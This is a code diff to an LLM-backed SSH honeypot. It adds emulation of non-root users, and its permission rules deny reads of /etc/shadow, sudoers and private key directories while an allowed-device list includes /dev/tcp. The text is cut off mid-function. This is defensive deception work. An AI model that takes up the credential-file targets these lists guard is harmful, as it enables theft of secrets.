@@ -1,0 +1,1251 @@
+diff --git a/internal/protocols/strategies/SSH/aicache.go b/internal/protocols/strategies/SSH/aicache.go
+index e615309..02aa8f1 100644
+--- a/internal/protocols/strategies/SSH/aicache.go
++++ b/internal/protocols/strategies/SSH/aicache.go
+@@ -87,14 +87,16 @@ func aiCached(cmd string) (string, bool) {
+ 
+ // aiStore remembers an answer. Contradictory answers are refused so the
+ // cache can't poison a profile (see consistentWithMachine).
+-func aiStore(cmd, out string) {
++func aiStore(cmd, out string) { aiStoreAs(cmd, cmd, out) }
++
++func aiStoreAs(key, cmd, out string) {
+ 	if out == "" || !consistentWithMachine(cmd, out) {
+ 		return
+ 	}
+ 	aiCache.Lock()
+ 	defer aiCache.Unlock()
+ 	aiLoadLocked()
+-	aiCache.m[machineSalt()+"|"+normalizeCmd(cmd)] = &aiCacheEnt{Out: out, At: time.Now().Unix()}
++	aiCache.m[machineSalt()+"|"+normalizeCmd(key)] = &aiCacheEnt{Out: out, At: time.Now().Unix()}
+ 	if len(aiCache.m) > aiCacheMax {
+ 		// drop the oldest quarter
+ 		type kv struct {
+@@ -203,7 +205,16 @@ var realismRejectDelay = 2 * time.Second
+ // must not freeze an error for everyone), and an answer that contradicts
+ // the machine profile is replaced by the fixed answer, never shown.
+ func askAI(cmd string, call func() (string, error), fixed string) string {
+-	if hit, ok := aiCached(cmd); ok {
++	return askAIAs("root", cmd, call, fixed)
++}
++
++// askAIAs keeps what each login was told apart: root's answers are not a user's.
++func askAIAs(user, cmd string, call func() (string, error), fixed string) string {
++	key := cmd
++	if user != "" && user != "root" {
++		key = user + "$ " + cmd
++	}
++	if hit, ok := aiCached(key); ok {
+ 		return hit
+ 	}
+ 	out, err := call()
+@@ -213,7 +224,7 @@ func askAI(cmd string, call func() (string, error), fixed string) string {
+ 	if !consistentWithMachine(cmd, out) {
+ 		return fixed
+ 	}
+-	aiStore(cmd, out)
++	aiStoreAs(key, cmd, out)
+ 	return out
+ }
+ 
+diff --git a/internal/protocols/strategies/SSH/fakefs.go b/internal/protocols/strategies/SSH/fakefs.go
+index a41431c..b1ccb04 100644
+--- a/internal/protocols/strategies/SSH/fakefs.go
++++ b/internal/protocols/strategies/SSH/fakefs.go
+@@ -126,6 +126,10 @@ type fakeFS struct {
+ 	forLoop int       // for loops running
+ 	lsAsked []string  // what the ls just run leaves to the answer table (fakefs_ls.go)
+ 	ptab    []procRow // the processes ps shows (proctable.go)
++	uid     int       // the login's own ids, 0 until asked for (who.go)
++	gid     int
++	asRoot  bool // a file command behind sudo
++	live    bool // set up: from now on what is written is the visitor's
+ 	ptried  bool
+ 	brk     byte // 'b' or 'c': a break or continue on its way to its loop
+ 
+@@ -383,6 +387,7 @@ func newFakeFSOf(user, ip, owner string) *fakeFS {
+ 	fs.seedSMS()
+ 	fs.seedProc()
+ 	fs.plantPasswords()
++	fs.live = true
+ 	return fs
+ }
+ 
+@@ -529,6 +534,9 @@ func (fs *fakeFS) get(p string) *fakeEnt {
+ 
+ func (fs *fakeFS) putFile(p string, e *fakeEnt) {
+ 	p = fs.resolve(p)
++	if fs.live && fs.plain() && fs.denied(p, true) {
++		return
++	}
+ 	if _, ok := fs.ents[p]; !ok && len(fs.ents) >= fakeFSMaxEnts {
+ 		return // full: the write silently goes nowhere
+ 	}
+@@ -907,7 +915,11 @@ func (fs *fakeFS) exec(line string, answer func(string) (string, string)) (out,
+ // `eval` recurse into it without double-locking.
+ func (fs *fakeFS) execLocked(line string, answer func(string) (string, string)) (string, string) {
+ 	fs.touch()
++	answer = fs.asVisitor(answer)
+ 	fs.ans = answer
++	if uid, _ := fs.ids(); uid != 0 {
++		fs.vars["UID"], fs.vars["EUID"] = strconv.Itoa(uid), strconv.Itoa(uid)
++	}
+ 	fs.refreshProc()
+ 	if fs.pend == nil { // what answers a question is not a command
+ 		fs.hist = append(fs.hist, line)
+@@ -1516,6 +1528,18 @@ unwrapped:
+ 	}
+ 	argv0 := args[0]
+ 	base := path.Base(argv0)
++	if !fs.nas && fs.user != "root" { // who.go
++		if sudo && !fs.asRoot {
++			fs.asRoot = true
++			defer func() { fs.asRoot = false }()
++		}
++		if fs.plain() && (base == argv0 || knownBins[base] != "" && sysDir(path.Dir(argv0))) {
++			if o, good, hit := fs.asPlain(args, stdin, answer); hit {
++				fs.exact = true
++				return o, good, "atlas-fakefs", true
++			}
++		}
++	}
+ 	if fs.nas && strings.Contains(argv0, "/") && fs.box.bins[base] && sysDir(path.Dir(argv0)) {
+ 		argv0 = base
+ 	}
+@@ -2415,6 +2439,14 @@ func (fs *fakeFS) rmCmd(args []string) (string, bool, string, bool) {
+ 			continue
+ 		}
+ 		if e != nil && fs.denied(rp, true) {
++			why := "Permission denied"
++			if !fs.nas && isUnder(rp, sharedDirs...) && !slices.Contains(sharedDirs, rp) {
++				why = "Operation not permitted" // somebody else's, in a sticky directory
++			}
++			errs = append(errs, "rm: cannot remove '"+a+"': "+why)
++			continue
++		}
++		if fs.unseen(rp) {
+ 			errs = append(errs, "rm: cannot remove '"+a+"': Permission denied")
+ 			continue
+ 		}
+@@ -2940,7 +2972,7 @@ func (fs *fakeFS) findCmd(args []string) (string, bool, string, bool) {
+ 		}
+ 		pref := strings.TrimSuffix(rp, "/") + "/"
+ 		for k, e := range fs.ents {
+-			if k != rp && (!strings.HasPrefix(k, pref) || path.Dir(k) != "/" && fs.denied(k, false)) {
++			if k != rp && (!strings.HasPrefix(k, pref) || path.Dir(k) != "/" && fs.unseen(k)) {
+ 				continue
+ 			}
+ 			if namePat != "" && re != nil && !re.MatchString(path.Base(k)) {
+@@ -3063,7 +3095,7 @@ func (fs *fakeFS) killCmd(cmd string, args []string) (string, bool, string, bool
+ 		}
+ 	}
+ 	var left []*fakeProc
+-	hit := map[string]bool{}
++	hit, mine := map[string]bool{}, map[string]bool{}
+ 	for _, pt := range pats {
+ 		hit[pt] = fs.runs(cmd, pt)
+ 	}
+@@ -3072,13 +3104,13 @@ func (fs *fakeFS) killCmd(cmd string, args []string) (string, bool, string, bool
+ 		for _, pt := range pats {
+ 			if strings.HasPrefix(pt, "%") {
+ 				if j, err := strconv.Atoi(pt[1:]); err == nil && jobOf[j] == p {
+-					hit[pt], gone = true, true
++					hit[pt], mine[pt], gone = true, true, true
+ 					break
+ 				}
+ 				continue
+ 			}
+ 			if strconv.Itoa(p.pid) == pt || cmd != "kill" && (strings.Contains(p.cmd, pt) || path.Base(strings.Fields(p.cmd)[0]) == pt) {
+-				hit[pt], gone = true, true
++				hit[pt], mine[pt], gone = true, true, true
+ 				break
+ 			}
+ 		}
+@@ -3093,6 +3125,11 @@ func (fs *fakeFS) killCmd(cmd string, args []string) (string, bool, string, bool
+ 	ok, all := false, true
+ 	for _, pt := range pats {
+ 		switch {
++		case hit[pt] && mine[pt]:
++			ok = true
++		case hit[pt] && fs.notYours(cmd, pt) != "":
++			all = false
++			b.WriteString(fs.notYours(cmd, pt))
+ 		case hit[pt]:
+ 			ok = true
+ 		case cmd == "pkill" || quiet: // pkill has nothing to say
+diff --git a/internal/protocols/strategies/SSH/fakefs_findgrep.go b/internal/protocols/strategies/SSH/fakefs_findgrep.go
+index 8d8b515..5fca63f 100644
+--- a/internal/protocols/strategies/SSH/fakefs_findgrep.go
++++ b/internal/protocols/strategies/SSH/fakefs_findgrep.go
+@@ -290,7 +290,7 @@ func (fs *fakeFS) treeOf(root string) []string {
+ 	pref := strings.TrimSuffix(root, "/") + "/"
+ 	var out []string
+ 	for k := range fs.ents {
+-		if k == root || strings.HasPrefix(k, pref) && !(path.Dir(k) != "/" && fs.denied(k, false)) {
++		if k == root || strings.HasPrefix(k, pref) && !(path.Dir(k) != "/" && fs.unseen(k)) {
+ 			out = append(out, k)
+ 		}
+ 	}
+diff --git a/internal/protocols/strategies/SSH/fakefs_ls.go b/internal/protocols/strategies/SSH/fakefs_ls.go
+index 74a3849..1746b15 100644
+--- a/internal/protocols/strategies/SSH/fakefs_ls.go
++++ b/internal/protocols/strategies/SSH/fakefs_ls.go
+@@ -95,7 +95,7 @@ func (fs *fakeFS) globExpand(pat string) []string {
+ 			var names []string
+ 			for k, e := range fs.ents {
+ 				n := path.Base(k)
+-				if k == "/" || path.Dir(k) != dir || strings.HasPrefix(n, ".") && !strings.HasPrefix(part, ".") {
++				if k == "/" || path.Dir(k) != dir || fs.unseen(k) || strings.HasPrefix(n, ".") && !strings.HasPrefix(part, ".") {
+ 					continue
+ 				}
+ 				if re.MatchString(n) && (sep == "" || e.dir) {
+diff --git a/internal/protocols/strategies/SSH/fakefs_proc.go b/internal/protocols/strategies/SSH/fakefs_proc.go
+index 7f9560c..3837ddd 100644
+--- a/internal/protocols/strategies/SSH/fakefs_proc.go
++++ b/internal/protocols/strategies/SSH/fakefs_proc.go
+@@ -533,6 +533,9 @@ func (fs *fakeFS) filterFile(args []string, answer func(string) (string, string)
+ 	if e == nil || e.dir || e.bin {
+ 		return "", 0, false
+ 	}
++	if fs.plain() && fs.denied(fs.resolve(f), false) {
++		return "", 0, false
++	}
+ 	return fs.runFilter(args[:len(args)-1], e.data, answer)
+ }
+ 
+diff --git a/internal/protocols/strategies/SSH/firewall_test.go b/internal/protocols/strategies/SSH/firewall_test.go
+index 87e0b9b..b64b9af 100644
+--- a/internal/protocols/strategies/SSH/firewall_test.go
++++ b/internal/protocols/strategies/SSH/firewall_test.go
+@@ -121,6 +121,7 @@ func TestFirewallErrorsAreTheRealOnes(t *testing.T) {
+ 		t.Fatalf("2>/dev/null still prints %q", out)
+ 	}
+ 	u := newFakeFS("admin", "198.51.100.7")
++	u.uid, u.gid = 1000, 1000 // as /etc/passwd says, which nobody answers here
+ 	if out := fwRun(t, u, "iptables -L"); !strings.Contains(out, "Permission denied (you must be root)") {
+ 		t.Fatalf("not root: %q", out)
+ 	}
+diff --git a/internal/protocols/strategies/SSH/nas.go b/internal/protocols/strategies/SSH/nas.go
+index 1b01759..38437d6 100644
+--- a/internal/protocols/strategies/SSH/nas.go
++++ b/internal/protocols/strategies/SSH/nas.go
+@@ -487,9 +487,12 @@ func (fs *fakeFS) nasAnswer(cmdline string) (string, string) {
+ 
+ // ---------------- permissions ----------------
+ 
+-// denied: this login may not read (or write) p. Only the second machine has
+-// users with less than root's rights to tell apart.
++// denied: this login may not read (or write) p. The first machine's
++// ordinary users are in who.go.
+ func (fs *fakeFS) denied(p string, write bool) bool {
++	if fs.plain() {
++		return fs.plainDenied(p, write)
++	}
+ 	if !fs.nas || fs.user == "root" {
+ 		return false
+ 	}
+@@ -522,6 +525,9 @@ func (fs *fakeFS) ownedBy(p string) (uid int, user string, gid int, group string
+ 		case own != "":
+ 			u, g, _ := strings.Cut(own, " ")
+ 			return officeIDs[u], u, officeIDs[g], g
++		case fs.user != "" && fs.user != "root" && fs.mine(p):
++			uid, gid := fs.ids()
++			return uid, fs.user, gid, groupName(fs.user, gid)
+ 		case under("/home/admin"):
+ 			return 1000, "admin", 1000, "admin"
+ 		case under("/home/accounting"):
+@@ -935,6 +941,9 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 		}
+ 		var ls []string
+ 		for k, v := range fs.vars {
++			if k == "UID" || k == "EUID" { // bash does not export them
++				continue
++			}
+ 			if k != "?" && k != "HOSTNAME" && k != "HOSTTYPE" && k != "OSTYPE" {
+ 				ls = append(ls, k+"="+v)
+ 			}
+diff --git a/internal/protocols/strategies/SSH/pipex.go b/internal/protocols/strategies/SSH/pipex.go
+index 3c84b53..343ca13 100644
+--- a/internal/protocols/strategies/SSH/pipex.go
++++ b/internal/protocols/strategies/SSH/pipex.go
+@@ -170,6 +170,10 @@ unwrapped:
+ 				continue
+ 			}
+ 			p := fs.resolve(a)
++			if fs.denied(p, true) {
++				fs.side += "tee: " + a + ": Permission denied\n"
++				continue
++			}
+ 			e := fs.ents[p]
+ 			if e == nil {
+ 				e = &fakeEnt{}
+diff --git a/internal/protocols/strategies/SSH/script_run.go b/internal/protocols/strategies/SSH/script_run.go
+index 4dd5c62..10361c6 100644
+--- a/internal/protocols/strategies/SSH/script_run.go
++++ b/internal/protocols/strategies/SSH/script_run.go
+@@ -867,6 +867,8 @@ func special(name string, vars map[string]string) string {
+ 		return "hBc"
+ 	case "PPID":
+ 		return "4211" // sshd, as ps has it
++	case "UID", "EUID":
++		return "0" // an ordinary user's are among its variables (execLocked)
+ 	case "EPOCHSECONDS":
+ 		return strconv.FormatInt(time.Now().Unix(), 10)
+ 	case "@", "*":
+@@ -1155,6 +1157,9 @@ func (t *testArgs) one(flag, p string) bool {
+ 		return fs.linkOf(fs.resolve(p)) != ""
+ 	}
+ 	rp := fs.resolve(p)
++	if fs.plain() && fs.unseen(rp) {
++		return false
++	}
+ 	e := fs.ents[rp]
+ 	if e == nil && sysDir(rp) {
+ 		e = &fakeEnt{dir: true, exec: true, size: 4096}
+diff --git a/internal/protocols/strategies/SSH/shellpid.go b/internal/protocols/strategies/SSH/shellpid.go
+index 6d43a48..251835a 100644
+--- a/internal/protocols/strategies/SSH/shellpid.go
++++ b/internal/protocols/strategies/SSH/shellpid.go
+@@ -44,7 +44,8 @@ func (fs *fakeFS) setSelf(pid, ppid int, comm string) {
+ 	// root's capabilities, or none
+ 	uid, caps := 0, "000001ffffffffff"
+ 	if fs.user != "" && fs.user != "root" {
+-		uid, caps = 1000, "0000000000000000"
++		uid, _ = fs.ids()
++		caps = "0000000000000000"
+ 	}
+ 	groups := strconv.Itoa(uid)
+ 	id := fmt.Sprintf("%d\t%d\t%d\t%d", uid, uid, uid, uid)
+diff --git a/internal/protocols/strategies/SSH/ssh.go b/internal/protocols/strategies/SSH/ssh.go
+index f0ed96b..1b6de6b 100644
+--- a/internal/protocols/strategies/SSH/ssh.go
++++ b/internal/protocols/strategies/SSH/ssh.go
+@@ -59,13 +59,15 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 							if command.Plugin != "" {
+ 								if cp, ok := plugin.GetCommand(command.Plugin); ok {
+ 									fixed := commandOutput
+-									commandOutput = askAI(input, func() (string, error) {
++									commandOutput = askAIAs(sess.User(), input, func() (string, error) {
++										conf := plugins.ConfigFromServiceConf(servConf)
++										conf.Prompt += whoNote(sess.User()) // ATLAS//ICE (who.go)
+ 										out, err := cp.Execute(context.Background(), plugin.CommandRequest{
+ 											Command:  input,
+ 											ClientIP: host,
+ 											Protocol: "ssh",
+ 											History:  plugins.MessagesToPlugin(histories),
+-											Config:   plugins.ConfigFromServiceConf(servConf),
++											Config:   conf,
+ 										})
+ 										if err != nil {
+ 											log.Errorf("plugin %q execute error: %s", command.Plugin, err.Error())
+diff --git a/internal/protocols/strategies/SSH/sudo_test.go b/internal/protocols/strategies/SSH/sudo_test.go
+index 3c4e6c7..7dbcbdc 100644
+--- a/internal/protocols/strategies/SSH/sudo_test.go
++++ b/internal/protocols/strategies/SSH/sudo_test.go
+@@ -84,7 +84,7 @@ func TestSudoAsksTheUsersOwnPassword(t *testing.T) {
+ // front of a command that is not there and does not fail.
+ func TestUnknownWordIsNotSilent(t *testing.T) {
+ 	silent := func(string) (string, string) { return "", "LLMHoneypot" }
+-	s := newShellSession("SSHhist", "xr", "198.51.100.43")
++	s := newShellSession("SSHhist", "root", "198.51.100.43")
+ 	s.interactive = true
+ 	for c, want := range map[string]string{
+ 		"hist":                    "-bash: hist: command not found\n",
+diff --git a/internal/protocols/strategies/SSH/who.go b/internal/protocols/strategies/SSH/who.go
+new file mode 100644
+index 0000000..0ea2ce8
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/who.go
+@@ -0,0 +1,688 @@
++// ATLAS//ICE addition, not part of upstream Beelzebub.
++//
++// Who the visitor is on the first machine. Most logins are not root's, yet id said
++// uid=0 to all of them: here an ordinary user has an id of its own, a row in
++// /etc/passwd, and only the rights Ubuntu gives it.
++package SSH
++
++import (
++	"fmt"
++	"path"
++	"slices"
++	"strconv"
++	"strings"
++)
++
++const newUID = 1002 // the first one free after admin and accounting
++
++// plain: whoever runs this is not root, on the first machine.
++func (fs *fakeFS) plain() bool {
++	return !fs.nas && fs.user != "" && fs.user != "root" && !fs.asRoot
++}
++
++func isUnder(p string, dirs ...string) bool {
++	for _, d := range dirs {
++		if p == d || strings.HasPrefix(p, d+"/") {
++			return true
++		}
++	}
++	return false
++}
++
++// ---------------- accounts ----------------
++
++func passwdRow(passwd, user string) (uid, gid int, ok bool) {
++	for _, l := range strings.Split(passwd, "\n") {
++		if f := strings.Split(l, ":"); len(f) > 3 && f[0] == user {
++			uid, _ = strconv.Atoi(f[2])
++			gid, _ = strconv.Atoi(f[3])
++			return uid, gid, true
++		}
++	}
++	return 0, 0, false
++}
++
++// ids are the login's own, as /etc/passwd has them.
++func (fs *fakeFS) ids() (uid, gid int) {
++	switch {
++	case fs.nas && fs.user == fs.box.user:
++		return fs.box.uid, fs.box.uid
++	case fs.nas || fs.user == "" || fs.user == "root":
++		return 0, 0
++	case fs.uid != 0:
++		return fs.uid, fs.gid
++	case fs.ans == nil:
++		return newUID, newUID
++	}
++	fs.uid, fs.gid = newUID, newUID
++	text, _ := fs.ans("cat /etc/passwd")
++	if u, g, ok := passwdRow(text, fs.user); ok && u > 0 {
++		fs.uid, fs.gid = u, g
++	}
++	return fs.uid, fs.gid
++}
++
++func groupName(user string, gid int) string {
++	switch gid {
++	case 0:
++		return "root"
++	case 1:
++		return "daemon"
++	case 12:
++		return "man"
++	case 65534:
++		return "nogroup"
++	}
++	return user
++}
++
++// asVisitor corrects what the answer table says of root to who is asking.
++func (fs *fakeFS) asVisitor(answer func(string) (string, string)) func(string) (string, string) {
++	if answer == nil || fs.nas || fs.user == "" || fs.user == "root" {
++		return answer
++	}
++	return func(cmd string) (string, string) {
++		out, name := answer(cmd)
++		if !fs.plain() {
++			return out, name
++		}
++		if strings.HasPrefix(out, "root:x:0:0:") {
++			if _, _, ok := passwdRow(out, fs.user); !ok {
++				body := strings.TrimRight(out, "\n")
++				out = body + fmt.Sprintf("\n%s:x:%d:%d:,,,:%s:/bin/bash", fs.user, newUID, newUID, fs.home()) + out[len(body):]
++			}
++		}
++		if strings.Contains(out, "HOME=/root") {
++			var keep []string
++			for _, l := range strings.Split(out, "\n") {
++				k, _, _ := strings.Cut(strings.TrimPrefix(l, "declare -x "), "=")
++				v := map[string]string{"HOME": fs.home(), "PWD": fs.cwd, "OLDPWD": fs.vars["OLDPWD"]}
++				if to, ok := v[k]; ok {
++					if to == "" {
++						continue
++					}
++					l = strings.ReplaceAll(l, "=/root", "="+to)
++				}
++				keep = append(keep, l)
++			}
++			out = strings.Join(keep, "\n")
++		}
++		return strings.ReplaceAll(out, "no crontab for root", "no crontab for "+fs.user), name
++	}
++}
++
++// whoNote is what the model is told when the visitor is not root.
++func whoNote(user string) string {
++	if user == "" || user == "root" {
++		return ""
++	}
++	return fmt.Sprintf("\nIn this session the current user is NOT root: it is %s (uid %d unless /etc/passwd says otherwise), home is %s and the prompt ends with $. "+
++		"%s is not root and has no sudo rights: whatever needs root fails with the error the real program prints.\n", user, newUID, homeOf(user), user)
++}
++
++// idCmd is id and groups.
++func (fs *fakeFS) idCmd(base string, args []string) (string, bool) {
++	var one byte
++	names, user := false, ""
++	for _, a := range args {
++		if len(a) < 2 || a[0] != '-' {
++			user = a
++			continue
++		}
++		switch a {
++		case "--user":
++			a = "-u"
++		case "--group":
++			a = "-g"
++		case "--groups":
++			a = "-G"
++		case "--name":
++			a = "-n"
++		}
++		for _, c := range []byte(a[1:]) {
++			switch c {
++			case 'u', 'g', 'G':
++				one = c
++			case 'n':
++				names = true
++			}
++		}
++	}
++	who := user
++	if who == "" {
++		who = fs.user
++	}
++	uid, gid := fs.ids()
++	if who != fs.user {
++		ok := false
++		if fs.ans != nil {
++			text, _ := fs.ans("cat /etc/passwd")
++			uid, gid, ok = passwdRow(text, who)
++		}
++		if !ok && who != "root" {
++			fs.stderr = true
++			return base + ": ‘" + who + "’: no such user\n", false
++		}
++	}
++	type group struct {
++		id   int
++		name string
++	}
++	in := []group{{gid, groupName(who, gid)}}
++	if who == "admin" {
++		in = append(in, group{27, "sudo"}, group{999, "docker"})
++	}
++	var nums, words, both []string
++	for _, g := range in {
++		nums, words = append(nums, strconv.Itoa(g.id)), append(words, g.name)
++		both = append(both, fmt.Sprintf("%d(%s)", g.id, g.name))
++	}
++	switch {
++	case base == "groups" && user != "":
++		return who + " : " + strings.Join(words, " ") + "\n", true
++	case base == "groups", one == 'G' && names:
++		return strings.Join(words, " ") + "\n", true
++	case one == 'G':
++		return strings.Join(nums, " ") + "\n", true
++	case one == 'u' && names:
++		return who + "\n", true
++	case one == 'u':
++		return strconv.Itoa(uid) + "\n", true
++	case one == 'g' && names:
++		return in[0].name + "\n", true
++	case one == 'g':
++		return nums[0] + "\n", true
++	case names:
++		fs.stderr = true
++		return "id: cannot print only names or real IDs in default format\n", false
++	}
++	return fmt.Sprintf("uid=%d(%s) gid=%s groups=%s\n", uid, who, both[0], strings.Join(both, ",")), true
++}
++
++// ---------------- rights ----------------
++
++var (
++	sharedDirs = []string{"/tmp", "/var/tmp", "/dev/shm"}
++	shutDirs   = []string{"/root", "/etc/ssl/private", "/etc/sudoers.d", "/var/log/private", "/var/spool/cron/crontabs", "/lost+found"}
++	shutFiles  = []string{"/etc/shadow", "/etc/shadow-", "/etc/gshadow", "/etc/gshadow-", "/etc/sudoers"}
++	openDevs   = []string{"/dev/null", "/dev/zero", "/dev/full", "/dev/tty", "/dev/stdin", "/dev/stdout", "/dev/stderr", "/dev/random", "/dev/urandom", "/dev/tcp", "/dev/udp", "/dev/fd", "/dev/pts", "/proc/self"}
++)
++
++// systemTmp: what the system's own services keep in /tmp.
++func systemTmp(p string) bool {
++	return strings.HasPrefix(p, "/tmp/.X11-unix") || strings.HasPrefix(p, "/tmp/systemd-private-") || strings.HasPrefix(p, "/var/tmp/systemd-private-")
++}
++
++// mine: the visitor's own file. It can leave files nowhere but at home and in /tmp.
++func (fs *fakeFS) mine(p string) bool {
++	if e := fs.ents[p]; e != nil && e.own != "" {
++		u, _, _ := strings.Cut(e.own, " ")
++		return u == fs.user
++	}
++	return isUnder(p, homeOf(fs.user)) || isUnder(p, sharedDirs...) && !slices.Contains(sharedDirs, p) && !systemTmp(p)
++}
++
++// unseen: below a directory this user cannot enter.
++func (fs *fakeFS) unseen(p string) bool {
++	if !fs.plain() {
++		return fs.nas && fs.denied(p, false)
++	}
++	return !slices.Contains(shutDirs, p) && isUnder(p, shutDirs...)
++}
++
++// plainDenied is denied for an ordinary user of the first machine.
++func (fs *fakeFS) plainDenied(p string, write bool) bool {
++	if fs.mine(p) {
++		return false
++	}
++	if write {
++		uid, _ := fs.ids()
++		return !isUnder(p, openDevs...) && !slices.Contains(sharedDirs, p) &&
++			!isUnder(p, "/var/crash", "/var/lock", "/run/lock", "/var/mail/"+fs.user, "/run/user/"+strconv.Itoa(uid))
++	}
++	if isUnder(p, shutDirs...) || slices.Contains(shutFiles, p) {
++		return true
++	}
++	if e := fs.ents[p]; e != nil {
++		perm := permOf(path.Base(p), e)
++		return len(perm) > 7 && perm[7] != 'r'
++	}
++	return false
++}
++
++// plainGate stops what an ordinary user may not do. The files it may not touch are
++// taken out of the command, which goes on with the others: rest is what is left.
++func (fs *fakeFS) plainGate(base string, args []string, stdin string) (errs string, rest []string, stop bool) {
++	if out, hit := fs.rootOnly(base, args, stdin); hit {
++		return out, nil, true
++	}
++	var files []int // where the operands are
++	for i, a := range args {
++		if a != "" && a[0] != '-' {
++			files = append(files, i)
++		}
++	}
++	const no = "Permission denied"
++	const notYours = "Operation not permitted"
++	reads, writes := "", "" // how the program says it
++	why := no
++	switch base {
++	case "grep", "egrep", "fgrep", "zgrep":
++		if len(files) > 0 && !slices.ContainsFunc(args, func(a string) bool {
++			return strings.HasPrefix(a, "-e") || strings.HasPrefix(a, "-f") || strings.HasPrefix(a, "--regexp") || strings.HasPrefix(a, "--file")
++		}) {
++			files = files[1:] // the pattern
++		}
++		reads = base + ": %s"
++	case "cat", "tac", "nl", "wc", "md5sum", "sha1sum", "sha224sum", "sha256sum", "sha384sum", "sha512sum", "b2sum", "cksum", "sum", "base64", "strings", "more", "less", "cut", "uniq", "diff", "cmp", "zcat", "gzip", "gunzip", "bzip2", "xz", "od", "xxd", "hexdump", "rev", "fold":
++		reads = base + ": %s"
++	case "sed":
++		if len(files) > 0 {
++			files = files[1:]
++		}
++		reads = "sed: can't read %s"
++	case "sort":
++		reads = "sort: cannot read: %s"
++	case "head", "tail":
++		reads = base + ": cannot open '%s' for reading"
++	case "source", ".":
++		reads = fs.says() + "%s"
++	case "ls", "dir", "vdir", "stat":
++		for _, i := range files {
++			p := fs.resolve(args[i])
++			switch {
++			case fs.unseen(p):
++				errs += base + ": cannot access '" + args[i] + "': " + no + "\n"
++			case base != "stat" && slices.Contains(shutDirs, p) && !slices.ContainsFunc(args, func(a string) bool {
++				return strings.HasPrefix(a, "-") && !strings.HasPrefix(a, "--") && strings.Contains(a, "d")
++			}):
++				errs += base + ": cannot open directory '" + args[i] + "': " + no + "\n"
++			default:
++				continue
++			}
++			args[i] = ""
++		}
++		return fs.gated(errs, args, len(files))
++	case "cd":
++		if len(files) > 0 {
++			if p := fs.resolve(args[files[0]]); isUnder(p, shutDirs...) {
++				return fs.says() + "cd: " + args[files[0]] + ": " + no + "\n", nil, true
++			}
++		}
++		return "", args, false
++	case "find", "du":
++		for _, i := range files {
++			if p := fs.resolve(args[i]); strings.HasPrefix(args[i], "/") && isUnder(p, shutDirs...) && (i == 0 || args[i-1] != "-path" && args[i-1] != "-not" && args[i-1] != "!") {
++				return base + ": ‘" + args[i] + "’: " + no + "\n", nil, true
++			}
++		}
++		return "", args, false
++	case "mkdir":
++		writes = "mkdir: cannot create directory ‘%s’"
++	case "touch":
++		writes = "touch: cannot touch '%s'"
++	case "truncate":
++		writes = "truncate: cannot open '%s' for writing"
++	case "tee":
++		writes = "tee: %s"
++	case "rmdir":
++		writes = "rmdir: failed to remove '%s'"
++	case "chmod", "chown", "chgrp":
++		if len(files) == 0 {
++			return "", args, false
++		}
++		spec := args[files[0]]
++		files = files[1:]
++		writes, why = "chmod: changing permissions of '%s'", notYours
++		if base != "chmod" {
++			writes = base + ": changing ownership of '%s'"
++			if base == "chgrp" {
++				writes = "chgrp: changing group of '%s'"
++			}
++			if fs.givesAway(base, spec) {
++				for _, i := range files {
++					if p := fs.resolve(args[i]); fs.mine(p) && fs.ents[p] != nil {
++						errs += fmt.Sprintf(writes, args[i]) + ": " + notYours + "\n"
++						args[i] = ""
++					}
++				}
++			}
++		}
++	case "chattr":
++		grows := slices.ContainsFunc(args, func(a string) bool {
++			return len(a) > 1 && (a[0] == '+' || a[0] == '=') && strings.ContainsAny(a, "ia")
++		})
++		files = slices.DeleteFunc(files, func(i int) bool { return args[i][0] == '+' || args[i][0] == '=' })
++		for _, i := range files {
++			a := args[i]
++			p := fs.resolve(a)
++			if fs.missing(p) && !fs.unseen(p) {
++				continue // it says there is no such file
++			}
++			switch {
++			case fs.denied(p, false):
++				errs += "chattr: " + no + " while reading flags on " + a + "\n"
++			case grows || !fs.mine(p):
++				errs += "chattr: " + notYours + " while setting flags on " + a + "\n"
++			default:
++				continue
++			}
++			args[i] = ""
++		}
++		return fs.gated(errs, args, len(files))
++	case "cp", "mv", "ln", "install", "rename":
++		if len(files) < 2 {
++			return "", args, false
++		}
++		last := len(files) - 1
++		to := args[files[last]]
++		dst := fs.resolve(to)
++		from := args[files[0]]
++		if fs.denied(dst, true) {
++			if e := fs.ents[dst]; e != nil && e.dir || e == nil && sysDir(dst) {
++				to = strings.TrimSuffix(to, "/") + "/" + path.Base(from)
++			}
++			switch base {
++			case "mv", "rename":
++				return "mv: cannot move '" + from + "' to '" + to + "': " + no + "\n", nil, true
++			case "ln":
++				return "ln: failed to create symbolic link '" + to + "': " + no + "\n", nil, true
++			}
++			return base + ": cannot create regular file '" + to + "': " + no + "\n", nil, true
++		}
++		for _, i := range files[:last] {
++			p := fs.resolve(args[i])
++			switch {
++			case base == "mv" && fs.denied(p, true) && (fs.ents[p] != nil || fs.unseen(p) || !fs.fsZone(p)):
++				errs += "mv: cannot move '" + args[i] + "' to '" + to + "': " + no + "\n"
++			case base != "ln" && base != "mv" && fs.unseen(p):
++				errs += base + ": cannot stat '" + args[i] + "': " + no + "\n"
++			case base != "ln" && base != "mv" && fs.denied(p, false):
++				errs += base + ": cannot open '" + args[i] + "' for reading: " + no + "\n"
++			default:
++				continue
++			}
++			args[i] = ""
++		}
++		return fs.gated(errs, args, len(files)-1)
++	case "wget", "curl", "fetch":
++		for i, a := range args {
++			to := ""
++			switch {
++			case i > 0 && (args[i-1] == "-O" && base != "curl" || args[i-1] == "-o" && base == "curl" || args[i-1] == "--output" || args[i-1] == "--output-document"):
++				to = a
++			case base == "wget" && strings.HasPrefix(a, "-O") && len(a) > 2:
++				to = a[2:]
++			case strings.HasPrefix(a, "--output-document=") || strings.HasPrefix(a, "--output="):
++				_, to, _ = strings.Cut(a, "=")
++			}
++			if to != "" && to != "-" && fs.denied(fs.resolve(to), true) {
++				return cannotSave(base, to), nil, true
++			}
++		}
++		if fs.denied(fs.cwd, true) {
++			to := ""
++			for _, i := range files {
++				if strings.Contains(args[i], "/") || strings.Contains(args[i], ".") {
++					to = path.Base(args[i])
++				}
++			}
++			named := slices.ContainsFunc(args, func(a string) bool {
++				return strings.HasPrefix(a, "-O") || strings.HasPrefix(a, "--output-document") || strings.HasPrefix(a, "-P") || strings.HasPrefix(a, "--directory-prefix")
++			})
++			if to != "" && (base == "curl" && slices.Contains(args, "-O") || base != "curl" && !named) {
++				return cannotSave(base, to), nil, true
++			}
++		}
